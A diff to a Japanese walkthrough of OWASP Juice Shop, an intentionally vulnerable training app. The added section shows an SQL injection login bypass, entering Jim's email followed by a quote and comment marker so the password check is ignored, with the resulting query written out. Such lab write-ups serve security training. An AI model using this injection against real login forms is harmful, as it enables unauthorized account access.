@@ -236,7 +236,21 @@ SELECT * FROM Products WHERE ((name LIKE '%christmas%'))--
 表示された商品を買い物かごに追加し、チェックアウトすることで達成
 
 ### 14.Reset Jim's Password
-
+8.Login Adminを応用する  
+9.Password Strengthでメールアドレスはわかっている  
+```
+jim@juice-sh.op
+```
+下記のようにメールアドレス欄に値をいれる  
+```
+jim@juice-sh.op'--
+```
+そうすると下記のようなSQLとなり、
+```
+SELECT uid FROM account_table WHERE uid='jim@juice-sh.op'-- AND password = '任意の文字列'
+```
+```--```以降が無視され、uidを取得、ログイン成功となる  
+達成
 
 ### 15.Login Jim
 パスワードリマインダーを利用してパスワードを変更する  
